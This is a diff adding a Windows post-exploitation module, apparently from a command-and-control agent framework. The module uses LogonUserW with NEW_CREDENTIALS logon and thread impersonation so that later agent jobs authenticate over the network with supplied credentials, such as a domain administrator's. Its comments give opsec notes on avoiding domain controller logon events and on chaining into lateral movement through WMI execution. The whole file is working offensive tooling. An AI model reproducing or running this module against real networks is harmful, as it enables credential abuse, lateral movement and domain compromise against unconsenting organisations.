@@ -1,0 +1,128 @@
+# make_token.cube - create a logon token and impersonate it on the agent
+# thread (Rubeus make_token / incognito style), zero fork, pure FFI.
+#
+#   LogonUserW(user, domain, pass, LOGON32_LOGON_NEW_CREDENTIALS=9, WINNT50=3)
+#   -> ImpersonateLoggedOnUser(token)
+#
+# NEW_CREDENTIALS (the "runas /netonly" logon type) keeps the local identity
+# for local access but makes every NETWORK authentication negotiate with the
+# given credentials: SSPI/Kerberos requests the TGT/TGS on demand. The
+# impersonation lives on the agent's job thread, so every later job that runs
+# WITHOUT explicit credentials (e.g. `runbc lat.wmi_exec ... host=x.y.z`
+# without user=/pass=) authenticates as this identity - the natural-context
+# lateral chain. Use `make_token revert` (or restart the agent) to drop it.
+#
+# Side effects / opsec notes:
+#   - the impersonation persists across jobs on the same agent thread until
+#     revert; the beacon transport itself is not credential-based, so the
+#     C2 link survives.
+#   - no process is spawned; the token is a local logon session (no 4624 on
+#     the DC until the identity is actually used on the network).
+#
+# usage:
+#   runbc tok.make_token CORP\\domainadmin 'Password!'
+#   runbc tok.make_token revert
+#
+# META name: make_token
+# META desc: LogonUserW NEW_CREDENTIALS + thread impersonation (runas /netonly style, persists until revert)
+# META platform: windows
+# META pack: tok
+# META arg: user "DOMAIN\\user to impersonate ('revert' drops the impersonation)" required
+# META arg: pass "account password" default= secret
+
+#import types
+#import str
+
+lib("advapi32.dll")
+extern("int LogonUserW(const wchar* luser, const wchar* domain, const wchar* lpass, unsigned long logonType, unsigned long provider, void** token)")
+extern("int ImpersonateLoggedOnUser(void* token)")
+extern("int RevertToSelf()")
+lib("secur32.dll")
+extern("int GetUserNameExW(int fmt, void* nameBuf, unsigned long* bufLen)")
+
+LOGON32_LOGON_NEW_CREDENTIALS = 9
+LOGON32_PROVIDER_WINNT50 = 3
+NAME_SAM_COMPATIBLE = 2
+
+mt_out_tok = mem.new(8)    # LogonUserW token slot
+mt_out_len = mem.new(8)    # GetUserNameExW length slot
+mt_user = mem.new(1024)    # wide buffer for the current context name
+mt_h_vcall = 0
+
+def _mt_current_user():
+    mem.set_le(mt_out_len, 0, 8, 512)
+    gu_r = GetUserNameExW(NAME_SAM_COMPATIBLE, mem.ptr(mt_user), mem.ptr(mt_out_len))
+    if istype(gu_r, types.INT):
+        if gu_r != 0:
+            n_chars = mem.get_le(mt_out_len, 0, 8)
+            if n_chars > 512:
+                n_chars = 512
+            return enc.utf16lez_to_str(mem.read(mt_user, 0, n_chars * 2))
+    return "(unknown)"
+
+def main():
+    config.set("POLY", "FFI", 1)
+    if sys.platform() != "windows":
+        print("[make_token] windows-only module")
+        return 1
+    if args.count() < 1:
+        print("usage: make_token DOMAIN\\user password   |   make_token revert")
+        return 1
+    p_user = args.get(0)
+
+    if p_user == "revert":
+        rv = RevertToSelf()
+        if istype(rv, types.INT):
+            if rv != 0:
+                print("[make_token] reverted, context: " + _mt_current_user())
+                print("___JSON___{\"type\":\"token\",\"action\":\"revert\",\"ok\":1}")
+                return 0
+        print("[make_token] RevertToSelf failed")
+        return 1
+
+    p_pass = ""
+    if args.count() >= 2:
+        p_pass = args.get(1)
+    p_dom = ""
+    p_name = p_user
+    p_bs = text.find(p_user, "\\", 0)
+    if p_bs >= 0:
+        p_dom = str.slice(p_user, 0, p_bs)
+        p_name = str.slice(p_user, p_bs + 1, len(p_user))
+    print("[make_token] domain=[" + p_dom + "] user=[" + p_name + "]")
+
+    mem.set_le(mt_out_tok, 0, 8, 0)
+    lu_r = LogonUserW(p_name, p_dom, p_pass, LOGON32_LOGON_NEW_CREDENTIALS, LOGON32_PROVIDER_WINNT50, mem.ptr(mt_out_tok))
+    if istype(lu_r, types.INT):
+        if lu_r == 0:
+            print("[make_token] LogonUserW failed, GetLastError="
+                  + str(ffi.last_err()) + " (1326 = bad credentials)")
+            return 1
+    else:
+        print("[make_token] FFI fault on LogonUserW")
+        return 1
+    tok = mem.get_le(mt_out_tok, 0, 8)
+    if tok == 0:
+        print("[make_token] LogonUserW returned no token")
+        return 1
+
+    iv = ImpersonateLoggedOnUser(tok)
+    if istype(iv, types.INT):
+        if iv == 0:
+            print("[make_token] impersonation FAILED, GetLastError=" + str(ffi.last_err()))
+            return 1
+    else:
+        print("[make_token] FFI fault on ImpersonateLoggedOnUser")
+        return 1
+
+    print("[make_token] netonly token active: OUTBOUND AUTH now negotiates as")
+    print("[make_token] " + p_dom + "\\" + p_name + " (the thread / local identity stays")
+    print("[make_token] " + _mt_current_user() + " - that is normal for a")
+    print("[make_token] NEW_CREDENTIALS / 'runas /netonly' logon).")
+    print("[make_token] no-credential modules (smb_mount - -, ...) use these creds;")
+    print("[make_token] revert with: runbc tok.make_token revert")
+    print("___JSON___{\"type\":\"token\",\"action\":\"make\",\"user\":\""
+          + p_dom + "\\" + p_name + "\",\"ok\":1}")
+    return 0
+
+main()
